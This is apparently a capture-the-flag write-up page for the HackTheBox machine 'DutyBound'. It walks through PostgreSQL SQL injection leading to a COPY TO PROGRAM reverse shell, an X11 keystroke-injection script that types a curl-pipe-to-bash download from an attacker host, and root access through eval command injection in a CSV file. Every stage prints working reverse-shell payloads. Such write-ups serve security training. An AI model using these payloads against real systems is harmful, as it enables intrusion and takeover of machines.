@@ -1,0 +1,165 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8"/>
+<meta name="viewport" content="width=device-width,initial-scale=1"/>
+<meta name="theme-color" content="#030305"/>
+<title>DutyBound - HTB Write Up | pumkin</title>
+<meta name="description" content="HackTheBox DutyBound (Medium, Linux) write up: PostgreSQL SQL injection, X11 keystroke injection, and duty-rate script command injection."/>
+<link rel="icon" href="../cat.png"/>
+<style>
+*,*::before,*::after{margin:0;padding:0;box-sizing:border-box}
+:root{--bg:#030305;--border:rgba(255,255,255,.06);--text:#fafafa;--muted:#9ca3af;--dim:#6b7280;--purple:#c084fc;--emerald:#34d399}
+body{background:var(--bg);color:var(--text);font-family:'Inter',system-ui,-apple-system,sans-serif;min-height:100vh;overflow-x:hidden;position:relative}body::before{content:'';position:fixed;inset:0;background:linear-gradient(rgba(255,255,255,.015) 1px,transparent 1px),linear-gradient(90deg,rgba(255,255,255,.015) 1px,transparent 1px);background-size:60px 60px;z-index:0;pointer-events:none}.cyber-grid{position:fixed;inset:0;z-index:0;pointer-events:none;overflow:hidden}.cyber-grid::before{content:'';position:absolute;width:100%;height:100%;background:radial-gradient(circle at 50% 0%,rgba(168,85,247,.08),transparent 50%)}
+main{position:relative;z-index:1;min-height:100vh;width:100%;padding:2rem .75rem}@media(min-width:768px){main{padding:3rem 1rem}}.max-w{max-width:72rem;width:100%;margin:0 auto}.nav-row{display:flex;align-items:center;gap:1rem;margin-bottom:2rem;flex-wrap:wrap}.back-btn{display:inline-flex;align-items:center;gap:.5rem;padding:.5rem 1rem;border-radius:.75rem;background:rgba(255,255,255,.03);border:1px solid var(--border);color:var(--muted);text-decoration:none;font-family:monospace;font-size:.75rem;text-transform:uppercase;letter-spacing:.1em}.back-btn:hover{color:#c084fc;border-color:rgba(168,85,247,.5)}.icon-sm{width:14px;height:14px}.panel{background:#0a0b0f;border:1px solid var(--border);border-radius:1rem;overflow:hidden}.writeup-body{padding:1.25rem;max-width:none;margin:0 auto}@media(min-width:768px){.writeup-body{padding:2rem}}.meta{color:var(--dim);font-size:.75rem;font-family:monospace;letter-spacing:.1em;text-transform:uppercase;margin-bottom:1rem}h1{font-size:1.75rem;font-weight:800;text-transform:uppercase;margin-bottom:1.5rem}@media(min-width:768px){h1{font-size:2.5rem}}h2{font-size:1.25rem;color:var(--purple);margin:2.5rem 0 1rem;padding-bottom:.5rem;border-bottom:1px solid var(--border)}p,li{color:var(--muted);font-size:.95rem;line-height:1.75}p{margin-bottom:1rem}ul,ol{margin:0 0 1rem 1.25rem}li{margin-bottom:.25rem}strong{color:var(--text)}a{color:var(--purple)}code{font-family:monospace;font-size:.85rem;background:rgba(168,85,247,.1);color:var(--purple);padding:2px 6px;border-radius:6px}pre{background:rgba(0,0,0,.5);border:1px solid var(--border);border-radius:.75rem;padding:1rem;margin:1rem 0;font:.8rem/1.6 monospace;color:var(--emerald);white-space:pre-wrap;overflow-wrap:anywhere}.info-grid{display:grid;grid-template-columns:1fr;gap:.75rem;margin:1rem 0}@media(min-width:768px){.info-grid{grid-template-columns:repeat(3,1fr)}}.info-cell{background:rgba(0,0,0,.3);border:1px solid var(--border);border-radius:.75rem;padding:1rem}.lbl{color:var(--dim);font:.65rem monospace;text-transform:uppercase;letter-spacing:.1em;margin-bottom:.25rem}.val{font-size:.9rem;font-weight:600}.tag{display:inline-block;padding:2px 10px;border-radius:9999px;font:.7rem monospace;letter-spacing:.1em;text-transform:uppercase}.tag-medium{background:rgba(251,191,36,.1);border:1px solid rgba(251,191,36,.3);color:#fbbf24}.tag-linux{background:rgba(168,85,247,.1);border:1px solid rgba(168,85,247,.3);color:var(--purple)}.footer{text-align:center;padding-top:3rem;color:var(--dim);font:10px monospace;letter-spacing:.15em;text-transform:uppercase}
+</style>
+</head>
+<body><div class="cyber-grid"></div><main><div class="max-w">
+<div class="nav-row"><a href="../writeups.html" class="back-btn"><svg class="icon-sm" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="m12 19-7-7 7-7"/><path d="M19 12H5"/></svg>Write Ups</a><a href="../challenges.html" class="back-btn">Challenges</a><a href="../index.html" class="back-btn">Home</a></div>
+<div class="panel"><div class="writeup-body"><p class="meta">hackthebox / medium / linux</p><h1>DutyBound</h1>
+<div class="info-grid"><div class="info-cell"><div class="lbl">Platform</div><div class="val">HackTheBox</div></div><div class="info-cell"><div class="lbl">Difficulty</div><div class="val"><span class="tag tag-medium">Medium</span></div></div><div class="info-cell"><div class="lbl">OS</div><div class="val"><span class="tag tag-linux">Linux</span></div></div></div>
+
+<h2>Enumeration</h2><pre>PORT    STATE SERVICE  VERSION
+22/tcp  open  ssh      OpenSSH 8.9p1 Ubuntu 3ubuntu0.18 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 3e:ea:45:4b:c5:d1:6d:6f:e2:d4:d1:3b:0a:3d:a9:4f (ECDSA)
+|_  256 64:cc:75:de:4a:e6:a5:b4:73:eb:3f:1b:cf:b4:e3:94 (ED25519)
+80/tcp  open  http     nginx 1.18.0 (Ubuntu)
+|_http-server-header: nginx/1.18.0 (Ubuntu)
+|_http-title: Did not follow redirect to https://airsnacks.htb/
+443/tcp open  ssl/http nginx 1.18.0 (Ubuntu)
+| tls-nextprotoneg:
+|_  http/1.1
+|_http-server-header: nginx/1.18.0 (Ubuntu)
+|_ssl-date: TLS randomness does not represent time
+| tls-alpn:
+|_  http/1.1
+| ssl-cert: Subject: commonName=airsnacks.htb
+| Not valid before: 2026-08-26T08:17:18
+|_Not valid after:  2126-08-02T08:17:18
+|_http-title: Welcome · AirSnacks Self-Checkout
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</pre>
+
+<h2>Foothold</h2><p>Analyzing the web app, we arrive at a boarding pass scanner. We intercept the traffic using Burp Suite and repeat the request:</p><pre>POST /checkout/boarding-pass/verify
+
+{"raw":""}</pre><p>We have to introduce a valid BCBP code:</p><pre>{"raw":"M1DOE/JOHN            EABC123 HTBJFKBA 0123 297Y001A0001A16F&gt;50B0WW6297BBA 03123"}</pre><p>Adding a single comma to the payload triggers an internal error, hinting at SQL injection:</p><pre>{"detail":"unterminated quoted string at or near \"''')\"\nLINE 1: ...E/JOHN', 'BA', '0123', '297', 'HTB', 'JFK', '', '', 81, ''')\n                                                                   ^\n","error":"DCS_ERR_INTERNAL"}</pre><p>We can try to craft a SQL injection payload to gather information about the database, but no information is returned in the response:</p><pre>{"raw":"M1DOE/JOHN            EABC123 HTBJFKBA 0123 297Y001A0001A16F&gt;50B0WW6297BBA 03123'); select schema_name from information_schema.schemata;--"}
+
+Response:
+{"audit_ref":"aud_015dd18812ea","dest":"JFK","eligibility_token":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJjYXJ0X2lkIjoiY19lYjEwZGMxNDhlIiwicmVnaW1lIjoiSU5URVJOQVRJT05BTCIsImV4ZW1wdCI6dHJ1ZSwiZGVzdCI6IkpGSyIsImlhdCI6MTc5NjE2MTExOSwiZXhwIjoxNzk2MTYxNDE5fQ.hEKdxSPBsqIXySwwVdG4JrMU5SIrx2tzGfYu_5sSyMk","exempt":true,"regime":"INTERNATIONAL"}</pre><p>We can try a reverse shell payload using PostgreSQL <code>COPY TO PROGRAM</code>. The payload was taken from PayloadsAllTheThings:</p><pre>{"raw":"M1DOE/JOHN            EABC123 HTBJFKBA 0123 297Y001A0001A16F&gt;50B0WW6297BBA 03123'); COPY (SELECT '') TO PROGRAM 'bash -c \"bash -i &gt;&amp; /dev/tcp/10.10.16.70/9001 0&gt;&amp;1\"';--"}</pre><p>Do not forget to escape the commas, as they break the request. Start the listener and send the payload. We get a reverse shell as <code>postgres@dutyfree-kiosk7</code>.</p>
+
+<h2>Lateral Movement</h2><p>Pivot to <code>dutyfree-kiosk</code> through X11. That user runs a Firefox kiosk session on display <code>:0</code> with Openbox, and the display's access control is open. As <code>postgres</code>, <code>DISPLAY=:0 xset q</code> works.</p><pre>dutyfre+    1768  0.0  0.5 236828 20180 tty7     S    21:25   0:00 /usr/bin/openbox --startup /usr/lib/x86_64-linux-gnu/openbox-autostart OPENBOX
+dutyfre+    1771  0.6  9.5 3307416 382456 tty7   Sl   21:25   0:38 /snap/firefox/8803/usr/lib/firefox/firefox --kiosk https://airsnacks.htb</pre><p>Keystroke injection uses the Openbox <code>Ctrl+Alt+t</code> binding to launch an xterm as the session user.</p><p>Using Python 3 Xlib/XTEST, inject the shortcut and type a <code>curl ... | bash</code> one-liner to receive a shell as <code>dutyfree-kiosk</code>.</p><p>Prepare the listener and payload on the attacking machine:</p><pre>cat &gt; payload.sh &lt;&lt;'EOF'
+#!/bin/bash
+bash -i &gt;&amp; /dev/tcp/ATTACKER_IP/4444 0&gt;&amp;1
+EOF
+
+python3 -m http.server 8000
+
+nc -lvnp 4444</pre><p>Create <code>/tmp/inject.py</code> on the target:</p><pre>import os
+import time
+from Xlib import X, XK, display
+from Xlib.ext.xtest import fake_input
+
+d = display.Display(os.environ.get("DISPLAY", ":0"))
+
+def key(name, event):
+    fake_input(d, event, d.keysym_to_keycode(XK.string_to_keysym(name)))
+
+def type_text(text):
+    lo = d.display.info.min_keycode
+    hi = d.display.info.max_keycode
+    mapping = d.get_keyboard_mapping(lo, hi - lo + 1)
+    shift = d.keysym_to_keycode(XK.string_to_keysym("Shift_L"))
+
+    for char in text:
+        keysym = XK.string_to_keysym(char) or ord(char)
+        found = None
+
+        for code, symbols in zip(range(lo, hi + 1), mapping):
+            if keysym in symbols:
+                found = (code, symbols.index(keysym))
+                break
+
+        if found is None:
+            raise RuntimeError("Cannot type: " + repr(char))
+
+        code, index = found
+        shifted = index % 2 == 1
+
+        if shifted:
+            fake_input(d, X.KeyPress, shift)
+
+        fake_input(d, X.KeyPress, code)
+        fake_input(d, X.KeyRelease, code)
+
+        if shifted:
+            fake_input(d, X.KeyRelease, shift)
+
+        time.sleep(0.01)
+
+# Open xterm using Openbox binding.
+key("Control_L", X.KeyPress)
+key("Alt_L", X.KeyPress)
+key("t", X.KeyPress)
+key("t", X.KeyRelease)
+key("Alt_L", X.KeyRelease)
+key("Control_L", X.KeyRelease)
+d.sync()
+
+# Wait for xterm to appear and receive focus.
+time.sleep(1.5)
+
+command = "curl -fsSL http://ATTACKER_IP:8000/payload.sh | bash"
+type_text(command)
+key("Return", X.KeyPress)
+key("Return", X.KeyRelease)
+d.sync()</pre><p>Execute the script:</p><pre>python3 /tmp/inject.py</pre><p>The listener should receive the shell as <code>dutyfree-kiosk</code>, granting the user flag.</p>
+
+<h2>Privilege Escalation</h2><p>In <code>/opt</code>, the <code>dutyfree-kiosk</code> user has permission to read, write, and execute the <code>vrs</code> folder. Inside it there is a script and some data:</p><pre>#!/bin/bash
+set -euo pipefail
+
+RATES="/opt/vrs/data/duty-rates.csv"
+
+[ -s "$RATES" ] || exit 0
+
+# Validate CSV
+lineno=0
+while IFS=, read -r tax_class duty_pct vat_pct; do
+    (( ++lineno ))
+
+    if [[ -z "$tax_class" || -z "$duty_pct" || -z "$vat_pct" ]]; then
+        echo "apply-duty-rates: line $lineno: missing field" &gt;&amp;2
+        exit 1
+    fi
+
+    if ! [[ "$duty_pct" =~ ^[0-9]+$ &amp;&amp; "$vat_pct" =~ ^[0-9]+$ ]]; then
+        echo "apply-duty-rates: line $lineno: rate must be numeric" &gt;&amp;2
+        exit 1
+    fi
+
+    eval "${tax_class}=${duty_pct}"
+
+done &lt; "$RATES"
+
+for req in SPIRITS WINE BEER SNACKS CONFECTIONERY; do
+    if [[ -z "${!req:-}" ]]; then
+        echo "apply-duty-rates: required category ${req} not in file" &gt;&amp;2
+        exit 1
+    fi
+done
+
+# Replace table
+psql -v ON_ERROR_STOP=1 -qc \
+    "DELETE FROM duty_rate; COPY duty_rate FROM PROGRAM 'cat $RATES' WITH (FORMAT csv);"
+
+# Refresh checkout
+systemctl restart airsnacksdf</pre><p>This script reads duty rates, validates them, updates PostgreSQL, then restarts the checkout service.</p><p>The interesting part is <code>eval</code>:</p><pre>eval "${tax_class}=${duty_pct}"</pre><p><code>eval</code> takes a string and executes it as a Bash command. We can edit <code>duty-rates.csv</code>, resulting in command injection:</p><pre>SPIRITS=1;bash -c 'bash -i &gt;&amp; /dev/tcp/x.x.x.x/9001 0&gt;&amp;1' #,45,20
+WINE,25,20
+BEER,25,20
+SOFT_DRINKS,20,20
+SNACKS,20,20
+CONFECTIONERY,20,20
+WATER,0,0
+WATER,0,0</pre><p>We get a shell as root and the root flag.</p>
+</div></div><p class="footer">pumkin / write ups</p>
+</div></main></body></html>
